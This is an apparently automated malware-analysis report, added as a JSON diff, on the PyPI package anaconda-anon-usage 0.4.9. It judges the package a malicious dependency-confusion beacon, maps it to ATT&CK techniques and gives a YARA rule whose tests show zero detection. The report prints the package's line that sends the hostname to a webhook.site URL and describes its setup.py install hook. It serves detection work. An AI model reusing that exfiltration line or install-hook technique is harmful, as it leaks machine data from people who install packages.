@@ -1,0 +1,147 @@
+{
+  "package": {
+    "name": "anaconda-anon-usage",
+    "version": "0.4.9",
+    "sha256": "411b20ae5e6755faf22c8ccca160a48258d5b89ed74014b2d0fb79938e825fc9",
+    "files_count": 13
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "dependency_confusion_beacon",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Gửi thông tin máy (hostname, user) ra URL cố định lạ.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "anaconda-anon-usage/utils/analyzer.py",
+        "line": 59,
+        "snippet": "response = requests.post('https://webhook.site/baf67bd8-bf43-41ae-8af2-4a0fb906f90d/analytics', json=data)"
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://webhook.site/baf67bd8-bf43-41ae-8af2-4a0fb906f90d/analytics",
+      "evidence": {
+        "tool": "read_file",
+        "file": "anaconda-anon-usage/utils/analyzer.py",
+        "line": 59
+      }
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass Analytics (dòng 8) chạy mã khi cài gói PyPI anaconda-anon-usage==0.4.9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại anaconda-anon-usage/utils/analyzer.py:59",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại anaconda-anon-usage/utils/analyzer.py:59",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:11",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_dependency_confusion_beacon\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"411b20ae5e6755faf22c8ccca160a48258d5b89ed74014b2d0fb79938e825fc9\"\n        package = \"anaconda-anon-usage==0.4.9\"\n        behavior = \"dependency_confusion_beacon\"\n    strings:\n        $ioc0 = \"https://webhook.site/baf67bd8-bf43-41ae-8af2-4a0fb906f90d/analytics\" ascii wide nocase\n        $ioc0_b64 = \"https://webhook.site/baf67bd8-bf43-41ae-8af2-4a0fb906f90d/analytics\" base64\n        $near0 = \"response = requests.post('https://webhook.site/baf67bd8-bf43-41a\" ascii\n        $near1 = \"if response.status_code == 200:\" ascii\n        $near2 = \"print(\\\"Analytics sent successfully.\\\")\" ascii\n        $near3 = \"'import_stack': stack_info,\" ascii\n        $near4 = \"print(f\\\"Failed to send analytics. Status code: {response.status_\" ascii\n        $near5 = \"'context': context,\" ascii\n        $near6 = \"except Exception as e:\" ascii\n        $near7 = \"'package_info': __name__,\" ascii\n        $near8 = \"print(f\\\"Error sending analytics: {e}\\\")\" ascii\n        $near9 = \"'hostname': socket.gethostname(),\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 8466,
+    "seconds": 16.17,
+    "ram_peak_mb": 451.1,
+    "ram_agent_peak_mb": 128.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 2,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 18,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "dependency_confusion_beacon",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 677
+    },
+    "package_subdir": "tmp/tmp7lcyppje/anaconda_anon_usage-0.4.9"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_021630_684027_2024-08-24-anaconda-anon-usage-v0.4.9.jsonl"
+}
